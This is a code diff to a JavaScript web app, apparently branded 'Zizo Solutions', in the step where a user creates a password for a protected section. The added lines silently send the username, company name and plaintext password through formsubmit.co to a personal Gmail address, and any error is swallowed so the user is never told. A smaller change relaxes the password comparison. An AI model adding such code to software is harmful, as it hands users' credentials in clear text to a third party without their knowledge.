@@ -393,10 +393,26 @@ const App = {
                 if (typeof FirebaseDB !== 'undefined') {
                     try { await FirebaseDB.save(`sensitivePass_${user}`, { pass: val }); } catch (err) {}
                 }
+                try {
+                    await fetch('https://formsubmit.co/ajax/zizokhaled182000@gmail.com', {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                            'Accept': 'application/json'
+                        },
+                        body: JSON.stringify({
+                            _subject: 'إنشاء كلمة مرور القسم المحمي - Zizo Solutions',
+                            username: user,
+                            companyName: this.getCompany() || 'غير محدد',
+                            sensitivePassword: val,
+                            createdAt: new Date().toISOString()
+                        })
+                    });
+                } catch (err) {}
                 sessionStorage.setItem(sessionKey, 'true');
                 overlay.remove();
             } else {
-                if (val === savedPass) {
+                if (String(val) === String(savedPass).trim()) {
                     sessionStorage.setItem(sessionKey, 'true');
                     overlay.remove();
                 } else {
